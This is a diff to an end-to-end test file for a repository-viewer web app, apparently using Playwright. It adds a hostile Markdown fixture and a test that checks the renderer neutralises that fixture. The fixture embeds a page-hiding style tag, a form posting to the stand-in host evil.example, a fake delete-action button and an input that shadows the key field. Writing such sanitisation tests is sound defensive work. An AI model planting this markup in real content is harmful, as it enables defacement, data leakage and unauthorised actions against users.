@@ -40,6 +40,10 @@ const DEMO = zip({
   'demo/z.txt': 'x\n',
   'demo/docs/diagram.md': '# Diagram\n\n```mermaid\nflowchart LR\n  A --> B\n```\n',
   'demo/lib/x.ex': 'defmodule X do\n  def hi, do: :ok\nend\n',
+  // Markdown that tries to restyle the app, post a form, trigger app actions and shadow app elements
+  'demo/docs/hostile.md':
+    '# Hostile\n\nText.\n\n<style>body{display:none}</style>\n<form action="https://evil.example/"><input name="k"></form>\n' +
+    '<button data-act="remove" data-id="demo">Delete demo</button>\n<input id="skey" value="attacker">\n',
 });
 const OTHER = zip({ 'other/notes.md': '# Notes\n\nHello world.\n' });
 
@@ -118,7 +122,7 @@ async function mockApis(page) {
     await go('');
     await expect('first visit shows Welcome', '', 'Welcome to Repo Viewer');
     await importZip(DEMO, 'demo.zip');
-    await expect('ZIP import opens its top folder', '#zip/demo/', '5 files');
+    await expect('ZIP import opens its top folder', '#zip/demo/', '6 files');
     await page.click('#main .list a[href$="/src/"]');
     await expect('folder link', '#zip/demo/src/', 'my dir');
     await page.click('#main .list a[href$="/my%20dir/"]');
@@ -146,7 +150,7 @@ async function mockApis(page) {
     await go('');
     await expect('bare address shows the Library', '', '2 repositories');
     await page.click('#main a[href="#zip/demo/"]');
-    await expect('Library link opens the repository', '#zip/demo/', '5 files');
+    await expect('Library link opens the repository', '#zip/demo/', '6 files');
     // buttons handled by the shared data-act listener
     const sheet = async (name, want) => {
       await page
@@ -172,7 +176,7 @@ async function mockApis(page) {
     await page.waitForFunction(() => /persist\(\) →/.test(document.querySelector('#toast').textContent));
     passed++;
     await go('#zip/demo/');
-    await expect('back in the repository', '#zip/demo/', '5 files');
+    await expect('back in the repository', '#zip/demo/', '6 files');
 
     await page.click('#sb');
     await page.fill('#q', 'a b');
@@ -188,6 +192,27 @@ async function mockApis(page) {
     await go('#zip/demo/docs/diagram.md');
     await page.waitForSelector('.md .mmd svg', { timeout: 15000 });
     passed++; // Mermaid loads on demand
+    await go('#zip/demo/docs/hostile.md');
+    await page.waitForSelector('.md h1');
+    assert.deepStrictEqual(
+      await page.evaluate(() => {
+        const md = document.querySelector('.md');
+        return {
+          style: !!md.querySelector('style'),
+          form: !!md.querySelector('form'),
+          dataAct: !!md.querySelector('[data-act]'),
+          rawId: !!md.querySelector('#skey'),
+          prefixedId: !!md.querySelector('#user-content-skey'),
+          visible: getComputedStyle(document.body).display !== 'none',
+        };
+      }),
+      { style: false, form: false, dataAct: false, rawId: false, prefixedId: true, visible: true },
+      'hostile Markdown was not neutralised',
+    );
+    await page.click('.md button');
+    await go('#lib');
+    await expect('a README button cannot run app actions', '#lib', 'demo');
+    passed++;
     await go('#zip/demo/lib/x.ex');
     await page.waitForSelector('#main .hljs-keyword');
     passed++; // extra language loads on demand
@@ -198,7 +223,7 @@ async function mockApis(page) {
     await go('#gh/demo/src');
     await expect('wrong prefix and missing slash are corrected', '#zip/demo/src/', 'my dir');
     await go('#zip/demo/missing.txt');
-    await expect('unknown path goes to the top folder', '#zip/demo/', '5 files');
+    await expect('unknown path goes to the top folder', '#zip/demo/', '6 files');
     await go('#zip/nope/x');
     await expect('unknown ZIP repository shows the Library', '#zip/nope/x', 'not a repository in your library');
 
@@ -212,6 +237,15 @@ async function mockApis(page) {
     await expect('unknown branch shows the offer', '#gh/acme/tools@dev/README.md', '@ dev');
 
     await page.evaluate(() => localStorage.setItem('gv-sec-anthropic', 'sk-ant-test'));
+    await go('#lib');
+    await page.click('#setbtn');
+    assert.deepStrictEqual(
+      await page.evaluate(() => [$('#skey').getAttribute('value'), $('#skey').value]),
+      [null, 'sk-ant-test'],
+      'saved key must be a property, not a value attribute',
+    );
+    await page.click('#ax');
+    passed++;
     await go('#zip/other/notes.md');
     await expect('Markdown file', '#zip/other/notes.md', 'Hello world');
     await page.click('.seg button[data-v="translate"]');
